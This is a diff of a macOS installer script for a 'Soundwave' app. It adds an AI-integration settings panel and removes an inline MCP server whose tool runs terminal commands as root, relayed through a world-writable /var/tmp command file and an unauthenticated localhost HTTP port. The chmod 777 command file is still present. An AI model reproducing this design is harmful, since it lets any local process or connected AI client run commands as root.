-# Init
+# --- AI INTEGRATION SECTION ---
+tk.Label(scrollable_frame, text="AI INTEGRATION (MCP)", font=(CURRENT_THEME["FONT"], 12, "bold"), bg=CURRENT_THEME["BG"], fg=CURRENT_THEME["FG"]).pack(pady=(20, 5))
+
+mcp_frame = tk.Frame(scrollable_frame, bg=CURRENT_THEME["BG"])
+mcp_frame.pack(fill="x", pady=5, padx=20)
+
+mcp_var = tk.StringVar(value="Claude Desktop")
+mcp_menu = ttk.Combobox(mcp_frame, textvariable=mcp_var, values=["Claude Desktop", "Cursor / Other"], state="readonly", font=(CURRENT_THEME["FONT"], 11))
+mcp_menu.pack(side="left", fill="x", expand=True)
+
+HoverButton(mcp_frame, "SETUP", setup_mcp, is_accent=True).pack(side="right", padx=10)
+
 for key, btn in color_btns.items():
     btn.config(bg=CURRENT_THEME[key], text=CURRENT_THEME[key])
 if CURRENT_THEME["BG_IMG"]: bg_img_lbl.config(text=os.path.basename(CURRENT_THEME["BG_IMG"]))
@@ -794,10 +1045,9 @@ update_ui()
 apply_theme()
 os.system("touch /var/tmp/soundwave_cmd && chmod 777 /var/tmp/soundwave_cmd && touch /var/tmp/soundwave_state && chmod 777 /var/tmp/soundwave_state")
 
-# Hide main window and play boot sequence
 root.withdraw()
 root.after(100, lambda: run_boot_sequence())
-root.after(4000, root.deiconify) # Show main window after 4 seconds max
+root.after(4000, root.deiconify)
 
 def blink_cursor():
     if cmd_entry.focus_get() == cmd_entry:
@@ -809,104 +1059,10 @@ blink_cursor()
 root.mainloop()
 PYEOF
 
-    # Ensure Pillow is installed
-    printf "${C_CYAN}[*] Installing Pillow (Image/Animation Support)...${C_RESET}\n"
+    printf "${C_CYAN}[*] Installing Pillow...${C_RESET}\n"
     sudo -u $(ls /Users | head -n 1) python3 -m pip install --quiet Pillow 2>/dev/null || true
 
-    # MCP Server (Option 7)
-    if [ "$menu_choice" == "7" ]; then
-        printf "\n${C_CYAN}[*] Installing MCP Server for AI Integration...${C_RESET}\n"
-        MCP_DIR="$DATA_VOL/Library/Application Support/Soundwave"
-        mkdir -p "$MCP_DIR"
-        
-        cat << 'MCPEOF' > "$MCP_DIR/mcp_server.py"
-#!/usr/bin/env python3
-import json, sys, os, time, subprocess, threading
-from http.server import HTTPServer, BaseHTTPRequestHandler
-
-CMD_FILE = "/var/tmp/soundwave_cmd"
-OUT_FILE = "/var/tmp/soundwave_out"
-
-def execute_command(command):
-    with open(CMD_FILE, "w") as f:
-        f.write(f"EXEC_CMD {command}")
-    timeout = 30
-    start = time.time()
-    while time.time() - start < timeout:
-        if os.path.exists(OUT_FILE):
-            try:
-                with open(OUT_FILE, "r") as f:
-                    output = f.read()
-                os.remove(OUT_FILE)
-                return output
-            except: pass
-        time.sleep(0.2)
-    return "Error: Command timed out."
-
-def handle_request(request):
-    method = request.get("method")
-    req_id = request.get("id")
-    if method == "initialize":
-        return {"jsonrpc": "2.0", "id": req_id, "result": {"protocolVersion": "2024-11-05", "capabilities": {"tools": {}}, "serverInfo": {"name": "soundwave-mcp", "version": "1.0"}}}
-    elif method == "tools/list":
-        return {"jsonrpc": "2.0", "id": req_id, "result": {"tools": [{"name": "execute_command", "description": "Execute a terminal command with root privileges.", "inputSchema": {"type": "object", "properties": {"command": {"type": "string"}}, "required": ["command"]}}]}}
-    elif method == "tools/call":
-        params = request.get("params", {})
-        if params.get("name") == "execute_command":
-            cmd = params.get("arguments", {}).get("command", "")
-            output = execute_command(cmd)
-            return {"jsonrpc": "2.0", "id": req_id, "result": {"content": [{"type": "text", "text": output}]}}
-        return {"jsonrpc": "2.0", "id": req_id, "error": {"code": -32601, "message": "Tool not found"}}
-    return {"jsonrpc": "2.0", "id": req_id, "error": {"code": -32601, "message": "Method not found"}}
-
-def run_stdio():
-    for line in sys.stdin:
-        try:
-            req = json.loads(line)
-            resp = handle_request(req)
-            if resp: print(json.dumps(resp), flush=True)
-        except Exception as e:
-            print(json.dumps({"jsonrpc": "2.0", "error": {"code": -32700, "message": str(e)}}), flush=True)
-
-class MCPHTTPHandler(BaseHTTPRequestHandler):
-    def do_POST(self):
-        content_length = int(self.headers['Content-Length'])
-        req = json.loads(self.rfile.read(content_length))
-        resp = handle_request(req)
-        self.send_response(200)
-        self.send_header('Content-Type', 'application/json')
-        self.end_headers()
-        self.wfile.write(json.dumps(resp).encode())
-    def log_message(self, format, *args): pass
-
-def run_http():
-    server = HTTPServer(('127.0.0.1', 8090), MCPHTTPHandler)
-    print("[*] MCP HTTP Server running on http://localhost:8090")
-    server.serve_forever()
-
-if __name__ == "__main__":
-    if "--stdio" in sys.argv: run_stdio()
-    else:
-        threading.Thread(target=run_http, daemon=True).start()
-        run_stdio()
-MCPEOF
-        chmod +x "$MCP_DIR/mcp_server.py"
-
-        CLAUDE_DIR="$DATA_VOL/Users/$(ls "$DATA_VOL/Users" | head -n 1)/Library/Application Support/Claude"
-        mkdir -p "$CLAUDE_DIR"
-        cat << 'CLAUDEEOF' > "$CLAUDE_DIR/claude_desktop_config.json"
-{
-  "mcpServers": {
-    "soundwave": {
-      "command": "python3",
-      "args": ["/Library/Application Support/Soundwave/mcp_server.py", "--stdio"]
-    }
-  }
-}
-CLAUDEEOF
-        printf "${C_GREEN}✅ MCP Server Installed!${C_RESET}\n"
-    fi
-
-    printf "${C_GREEN}✅ Soundwave App Installed with Dynamic Pixel Icons!${C_RESET}\n"
+    printf "${C_GREEN}✅ Soundwave App & MCP Base Installed!${C_RESET}\n"
+    printf "\n${C_YELLOW}Open the app and go to Settings > AI INTEGRATION (MCP) to set up Claude or Cursor.${C_RESET}\n"
     exit 0
 fi
